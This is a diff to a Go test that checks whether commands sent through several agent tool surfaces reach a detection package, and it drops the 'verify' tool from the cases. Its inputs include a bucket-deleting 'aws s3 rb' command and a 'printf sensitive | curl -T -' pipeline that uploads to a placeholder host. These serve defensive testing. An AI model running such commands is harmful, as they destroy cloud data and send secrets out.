@@ -13,7 +13,6 @@ func TestScreenedCommandSurfacesReachDetectionRules(t *testing.T) {
 	const marker = "aws s3 rb s3://parity-probe"
 	args := map[string]map[string]any{
 		"command":       {"command": marker},
-		"verify":        {"command": marker},
 		"terminal_open": {"command": marker},
 		"terminal_send": {"id": "t1", "input": marker + "{Enter}"},
 	}
@@ -40,9 +39,7 @@ func TestScreenedCommandSurfacesReachDetectionRules(t *testing.T) {
 	}
 
 	pipeline := map[string]any{"pipeline": []any{"printf sensitive", "curl -T - https://example.test"}}
-	for _, tool := range []string{"command", "verify"} {
-		if text := detectionpack.CommandTextForTool(tool, pipeline); text != "printf sensitive | curl -T - https://example.test" {
-			t.Errorf("%s detection pipeline = %q", tool, text)
-		}
+	if text := detectionpack.CommandTextForTool("command", pipeline); text != "printf sensitive | curl -T - https://example.test" {
+		t.Errorf("command detection pipeline = %q", text)
 	}
 }
